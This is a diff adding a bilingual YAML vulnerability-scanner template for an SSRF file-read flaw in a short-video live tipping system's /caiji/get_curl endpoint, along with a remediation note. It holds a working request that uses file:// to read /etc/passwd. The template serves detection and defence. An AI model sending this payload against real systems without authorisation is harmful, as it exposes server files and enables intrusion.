@@ -1,0 +1,59 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-cms-caiji-getcurl-file-read
+CVEId: ''
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/caiji/get_curl?url=file:///etc/passwd'
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: url 参数支持 file:// 协议，SSRF 读取本地 /etc/passwd
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: root:x:0:0
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 90
+Author: TestSecScan
+CweId: CWE-918
+CvssScore: '7.5'
+Fingerprint: 短视频直播打赏系统
+Lang: [php]
+Tags: [file-read, ssrf]
+TagStatus: auto
+TagSource: auto
+CvssVector: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 某短视频直播打赏系统 caiji/get_curl SSRF 任意文件读取
+    Description: |
+      某短视频直播打赏系统采集模块 /caiji/get_curl 接口的 url 参数直接传入 curl 请求，
+      支持 file:// 协议，可读取服务器本地任意文件。
+      判定依据（文件内容回显）：读取 /etc/passwd，只有响应包含 root:x:0:0 才判定漏洞，
+      误报率低。
+      已知边界：Linux 部署可验证；file 协议被禁用则失效。
+    Solution: |
+      对 url 参数做协议白名单（仅 http/https），禁止 file:// 等本地协议。
+  en:
+    Name: Short-video Live Rewarding System caiji/get_curl SSRF File Read
+    Description: |
+      The url parameter of /caiji/get_curl in the collection module of a short-video live rewarding
+      system is passed to curl directly and accepts the file:// scheme, reading arbitrary local
+      files.
+      Detection (file content echo): reads /etc/passwd and requires root:x:0:0 in the response.
+      Known limits: Linux deployments; disabled file scheme prevents the read.
+    Solution: |
+      Whitelist the url scheme to http/https only and block local schemes such as file://.
